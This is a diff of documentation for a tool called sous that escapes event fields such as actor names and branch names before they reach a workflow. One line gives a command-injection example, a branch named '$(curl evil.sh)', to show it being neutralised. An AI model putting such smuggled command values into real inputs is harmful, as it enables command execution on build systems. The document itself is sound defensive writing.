@@ -250,8 +250,9 @@ sous builds `args.event` from the source's event with these checks.
 - `actor.name` keeps the same characters plus `[` and `]`. sous writes every other character,
   `%` too, and a leading `-`, `+` or `#`, as the `%XX` escapes of its UTF-8 bytes, so `Jane Doe` reaches
   the run as `Jane%20Doe`. No two names come out the same. A name longer than 200 characters is
-  cut and ends in `%%`.
-- `item` holds numbers, booleans, and strings of the same character set up to 200 characters, or
+  cut and ends in `%%`. sous checks a claim's event again when it starts the run, and keeps the
+  name as the claim holds it, so the run gets it written once.
+- `item` holds numbers of zero or more, booleans, and strings of the same character set up to 200 characters, or
   lists of those. sous replaces every other character, and a leading `-`, `+` or `#`, with `_`. A branch named
   `$(curl evil.sh)` reaches the workflow as `__curl_evil.sh_`, and one named `#skip` as `_skip`,
   so a shell never reads the rest of a command as a comment.
